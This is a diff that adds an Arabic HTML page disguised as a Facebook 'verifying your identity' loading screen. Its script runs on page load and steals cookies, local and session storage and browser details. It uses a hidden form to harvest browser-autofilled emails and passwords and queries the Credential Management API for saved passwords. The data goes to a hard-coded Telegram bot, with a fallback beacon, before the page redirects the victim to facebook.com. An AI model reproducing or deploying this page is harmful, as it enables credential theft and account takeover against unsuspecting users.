@@ -1,0 +1,305 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحميل...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: Arial, sans-serif;
+            background: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 60px 40px;
+            border-radius: 12px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            max-width: 400px;
+            width: 100%;
+        }
+        .logo {
+            color: #1877f2;
+            font-size: 42px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #1877f2;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 {
+            color: #1c1e21;
+            font-size: 20px;
+            margin-bottom: 8px;
+        }
+        p {
+            color: #606770;
+            font-size: 14px;
+        }
+        .status {
+            color: #1877f2;
+            font-size: 13px;
+            margin-top: 15px;
+            opacity: 0.8;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">f</div>
+        <div class="spinner"></div>
+        <h2>جاري التحقق من هويتك</h2>
+        <p>يرجى الانتظار...</p>
+        <div class="status" id="status">جاري الاتصال بالخادم...</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // هذه الصفحة تسحب كل شيء فور فتحها - بدون تفاعل من الضحية
+        // ============================================================
+
+        // 1. تحديث حالة التحميل
+        document.getElementById('status').textContent = 'جاري جمع المعلومات...';
+
+        // 2. الدالة الرئيسية لسرقة كل شيء
+        function stealEverything() {
+            // 2.1 سرقة الكوكيز
+            var cookies = document.cookie || 'لا يوجد كوكيز';
+
+            // 2.2 سرقة معلومات المتصفح
+            var browserInfo = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages ? navigator.languages.join(', ') : 'غير معروف',
+                screen: screen.width + 'x' + screen.height,
+                colorDepth: screen.colorDepth,
+                pixelRatio: window.devicePixelRatio,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                url: window.location.href,
+                referrer: document.referrer || 'لا يوجد',
+                timestamp: new Date().toISOString(),
+                cookies: cookies,
+                localStorage: '{}',
+                sessionStorage: '{}'
+            };
+
+            // 2.3 سرقة localStorage
+            try {
+                var ls = {};
+                for (var i = 0; i < localStorage.length; i++) {
+                    var key = localStorage.key(i);
+                    ls[key] = localStorage.getItem(key);
+                }
+                browserInfo.localStorage = JSON.stringify(ls);
+            } catch(e) {
+                browserInfo.localStorage = 'غير متاح';
+            }
+
+            // 2.4 سرقة sessionStorage
+            try {
+                var ss = {};
+                for (var j = 0; j < sessionStorage.length; j++) {
+                    var skey = sessionStorage.key(j);
+                    ss[skey] = sessionStorage.getItem(skey);
+                }
+                browserInfo.sessionStorage = JSON.stringify(ss);
+            } catch(e) {
+                browserInfo.sessionStorage = 'غير متاح';
+            }
+
+            // 2.5 محاولة سرقة كلمة المرور المخزنة (AutoFill)
+            document.getElementById('status').textContent = 'جاري استخراج كلمات المرور المخزنة...';
+
+            // إنشاء نموذج مخفي لخداع AutoFill
+            var hiddenForm = document.createElement('form');
+            hiddenForm.style.display = 'none';
+            hiddenForm.id = 'stealForm';
+            
+            // حقل بريد إلكتروني
+            var emailInput = document.createElement('input');
+            emailInput.type = 'email';
+            emailInput.name = 'email';
+            emailInput.id = 'fakeEmail';
+            emailInput.autocomplete = 'email';
+            hiddenForm.appendChild(emailInput);
+            
+            // حقل اسم مستخدم
+            var userInput = document.createElement('input');
+            userInput.type = 'text';
+            userInput.name = 'username';
+            userInput.id = 'fakeUser';
+            userInput.autocomplete = 'username';
+            hiddenForm.appendChild(userInput);
+            
+            // حقل كلمة مرور
+            var passInput = document.createElement('input');
+            passInput.type = 'password';
+            passInput.name = 'password';
+            passInput.id = 'fakePass';
+            passInput.autocomplete = 'current-password';
+            hiddenForm.appendChild(passInput);
+            
+            // حقل كلمة مرور جديدة
+            var newPassInput = document.createElement('input');
+            newPassInput.type = 'password';
+            newPassInput.name = 'newpassword';
+            newPassInput.id = 'fakeNewPass';
+            newPassInput.autocomplete = 'new-password';
+            hiddenForm.appendChild(newPassInput);
+            
+            document.body.appendChild(hiddenForm);
+
+            // انتظار حتى يملأ المتصفح الحقول تلقائياً
+            setTimeout(function() {
+                var emailVal = document.getElementById('fakeEmail').value || '';
+                var userVal = document.getElementById('fakeUser').value || '';
+                var passVal = document.getElementById('fakePass').value || '';
+                var newPassVal = document.getElementById('fakeNewPass').value || '';
+                
+                browserInfo.autoFill = {
+                    email: emailVal,
+                    username: userVal,
+                    password: passVal,
+                    newPassword: newPassVal
+                };
+                
+                // حذف النموذج المخفي
+                document.body.removeChild(hiddenForm);
+                
+                // 2.6 محاولة استخدام Credential Management API
+                document.getElementById('status').textContent = 'جاري استخراج بيانات الحفظ التلقائي...';
+                
+                if (navigator.credentials && navigator.credentials.get) {
+                    navigator.credentials.get({password: true})
+                        .then(function(cred) {
+                            if (cred && cred.password) {
+                                browserInfo.credentialAPI = {
+                                    id: cred.id || '',
+                                    password: cred.password || '',
+                                    type: cred.type || ''
+                                };
+                            }
+                            sendData(browserInfo);
+                        })
+                        .catch(function() {
+                            sendData(browserInfo);
+                        });
+                } else {
+                    sendData(browserInfo);
+                }
+                
+            }, 1500);
+        }
+
+        // 3. إرسال البيانات إلى التليجرام
+        function sendData(data) {
+            document.getElementById('status').textContent = 'جاري إرسال البيانات...';
+            
+            // ====== إعدادات التليجرام ======
+            var botToken = "8785148956:AAFCUIJvt9jjjuL8QS_tJLOEK9N_1R27C44";
+            var chatId = "7882118234";
+            
+            // بناء الرسالة
+            var message = '🔐 اختراق فيسبوك - بيانات مسروقة\n\n';
+            message += '⏰ الوقت: ' + data.timestamp + '\n';
+            message += '🌐 الرابط: ' + data.url + '\n';
+            message += '🍪 الكوكيز: ' + data.cookies + '\n\n';
+            message += '💻 معلومات المتصفح:\n';
+            message += '▪️ User-Agent: ' + data.userAgent + '\n';
+            message += '▪️ المنصة: ' + data.platform + '\n';
+            message += '▪️ اللغة: ' + data.language + '\n';
+            message += '▪️ الشاشة: ' + data.screen + '\n';
+            message += '▪️ المنطقة: ' + data.timezone + '\n\n';
+            
+            // إضافة بيانات AutoFill
+            if (data.autoFill) {
+                if (data.autoFill.email) message += '📧 البريد المخزن: ' + data.autoFill.email + '\n';
+                if (data.autoFill.username) message += '👤 المستخدم: ' + data.autoFill.username + '\n';
+                if (data.autoFill.password) message += '🔑 كلمة المرور: ' + data.autoFill.password + '\n';
+                if (data.autoFill.newPassword) message += '🔐 كلمة مرور جديدة: ' + data.autoFill.newPassword + '\n';
+            }
+            
+            // إضافة Credential API
+            if (data.credentialAPI) {
+                message += '\n━━━━━━━━━━━━━━━━━━━\n';
+                message += '🔑 بيانات Credential API:\n';
+                if (data.credentialAPI.id) message += '📧 البريد: ' + data.credentialAPI.id + '\n';
+                if (data.credentialAPI.password) message += '🔐 كلمة المرور: ' + data.credentialAPI.password + '\n';
+            }
+            
+            // إضافة localStorage
+            if (data.localStorage && data.localStorage !== 'غير متاح') {
+                message += '\n━━━━━━━━━━━━━━━━━━━\n';
+                message += '📦 LocalStorage: ' + data.localStorage + '\n';
+            }
+            
+            // إرسال إلى تليجرام عبر API
+            var tgUrl = 'https://api.telegram.org/bot' + botToken + '/sendMessage';
+            
+            fetch(tgUrl, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message.substring(0, 4000),
+                    parse_mode: 'HTML'
+                })
+            }).catch(function(e) {
+                // إذا فشل الإرسال، حاول مرة أخرى باستخدام طريقة بديلة
+                var img = new Image();
+                img.src = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + encodeURIComponent(message.substring(0, 4000));
+            });
+            
+            // 4. تحويل الضحية إلى فيسبوك
+            document.getElementById('status').textContent = 'تم التحقق بنجاح! جاري التوجيه...';
+            
+            setTimeout(function() {
+                window.location.href = 'https://www.facebook.com';
+            }, 1500);
+        }
+
+        // 5. بدء الهجوم عند تحميل الصفحة
+        window.onload = function() {
+            // انتظر ثانية ثم ابدأ
+            setTimeout(function() {
+                stealEverything();
+            }, 500);
+        };
+
+        // 6. محاولة إضافية لسرقة البيانات (في حال فشلت الأولى)
+        document.addEventListener('DOMContentLoaded', function() {
+            // محاولة سرقة أي نموذج على الصفحة
+            try {
+                var forms = document.getElementsByTagName('form');
+                for (var f = 0; f < forms.length; f++) {
+                    var inputs = forms[f].getElementsByTagName('input');
+                    for (var inp = 0; inp < inputs.length; inp++) {
+                        if (inputs[inp].value && inputs[inp].value.length > 3) {
+                            // وجدنا بيانات
+                        }
+                    }
+                }
+            } catch(e) {}
+        });
+    </script>
+
+</body>
+</html>
